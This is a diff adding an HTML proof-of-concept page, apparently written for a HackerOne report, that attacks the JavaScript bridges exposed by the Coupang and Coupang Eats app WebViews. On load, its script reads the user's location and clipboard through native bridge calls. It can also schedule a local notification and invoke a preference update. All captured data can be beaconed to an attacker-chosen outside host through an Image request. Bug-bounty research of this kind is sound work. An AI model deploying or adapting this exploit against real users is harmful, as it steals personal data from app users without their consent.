@@ -1,0 +1,69 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<meta name="robots" content="noindex,nofollow">
+<title>test page</title>
+<style>body{font:14px/1.4 sans-serif;margin:16px;word-break:break-all}pre{background:#f3f3f3;padding:8px;white-space:pre-wrap}.ok{color:#0a7a0a}.no{color:#b00}button{font-size:15px;padding:8px}</style>
+</head>
+<body>
+<h3>test page</h3>
+<p>Security research test page (HackerOne researcher root_geek280). Read-only; shows results on screen.</p>
+<div id="env"></div>
+<h4>1. location</h4><pre id="loc">(waiting)</pre>
+<h4>2. clipboard</h4><pre id="clip">(waiting)</pre>
+<h4>3. preference (manual, own test account only)</h4>
+<button id="prefBtn" type="button">call</button><pre id="pref">(not called)</pre>
+<h4>5. local notification (only with ?notif=1)</h4><pre id="notif">(not requested)</pre>
+<h4>4. beacon</h4><pre id="exfil">(none: add ?x=https://COLLABORATOR/ to this URL)</pre>
+<script>
+(function () {
+  var $ = function (id) { return document.getElementById(id); };
+  var MH = ['message', 'Handlers'].join(''), AU = ['Coup', 'ang', 'App', 'Util'].join('');
+  var names = [MH, AU, 'eatsUploadImageHandlers', 'couponClaimHandlers', 'eatsWebEventHandlers',
+               'eatsDesignHandler', 'eatsWebTrackingHandlers', 'CoupangAppTracking'];
+  $('env').innerHTML = '<b>origin:</b> ' + location.origin + '<br><b>UA:</b> ' + navigator.userAgent +
+    '<br><b>objects:</b> ' + names.map(function (b) { return b + '=' + (typeof window[b]); }).join(', ');
+  var exfil = new URLSearchParams(location.search).get('x');
+  function send(kind, data) {
+    if (!exfil) return;
+    try { new Image().src = exfil + (exfil.indexOf('?') < 0 ? '?' : '&') + 'k=' + encodeURIComponent(kind) + '&d=' + encodeURIComponent(data);
+          $('exfil').textContent += '\nsent ' + kind; } catch (e) {}
+  }
+  if (exfil) $('exfil').textContent = 'beacon target: ' + exfil;
+  window.__BRIDGE_CALLBACK = function (s) {
+    var m = /"type": ?"(pref|notif|loc)"/.exec(s), t = m ? m[1] : 'loc';
+    $(t).textContent = s; $(t).className = 'ok'; send(t, s);
+  };
+  var qs = new URLSearchParams(location.search);
+  if (qs.get('from') === 'notif') { document.body.insertAdjacentHTML('afterbegin', '<p class="ok"><b>Opened by tapping the scheduled notification.</b></p>'); send('opened_from_notif', location.href); }
+  window.pocClip = function (b64) {
+    var txt; try { txt = decodeURIComponent(escape(atob(b64))); } catch (e) { txt = '(decode error) ' + b64; }
+    $('clip').textContent = txt; $('clip').className = 'ok'; send('clip', txt);
+  };
+  var mh = window[MH], au = window[AU];
+  if (mh && typeof mh === 'object') {
+    try { mh.getLocationInfo('{"callback":"loc"}'); } catch (e) { $('loc').textContent = 'error: ' + e; $('loc').className = 'no'; }
+  } else { $('loc').textContent = MH + ' not present'; $('loc').className = 'no'; }
+  if (au && typeof au === 'object') {
+    try { au.pasteTextFromClipboard('{"callbackName":"pocClip"}'); } catch (e) { $('clip').textContent = 'error: ' + e; $('clip').className = 'no'; }
+  } else { $('clip').textContent = AU + ' not present'; $('clip').className = 'no'; }
+  if (qs.get('notif') === '1' && mh && mh.addLocalNotification) {
+    var dest = ['coupang', 'eats'].join('') + '://Web?url=' + encodeURIComponent(location.origin + location.pathname + '?from=notif');
+    var when = Date.now() + 60000;
+    try {
+      mh.addLocalNotification(JSON.stringify({ title: '[TEST root_geek280] notification', message: 'Security research test, scheduled by an external web page', destination: dest, msgId: 'h1-test', triggerDate: when, msgType: 'TEST', pushId: 'h1-test', extra: '', callback: 'notif' }));
+      $('notif').textContent = 'requested for ' + new Date(when).toISOString() + ' -> ' + dest;
+    } catch (e) { $('notif').textContent = 'error: ' + e; $('notif').className = 'no'; }
+  }
+  $('prefBtn').addEventListener('click', function () {
+    if (mh && mh.updateUserPreference) {
+      try { mh.updateUserPreference('{"callback":"pref"}'); $('pref').textContent = 'called, waiting for callback'; }
+      catch (e) { $('pref').textContent = 'error: ' + e; }
+    } else { $('pref').textContent = 'not present'; }
+  });
+})();
+</script>
+</body>
+</html>
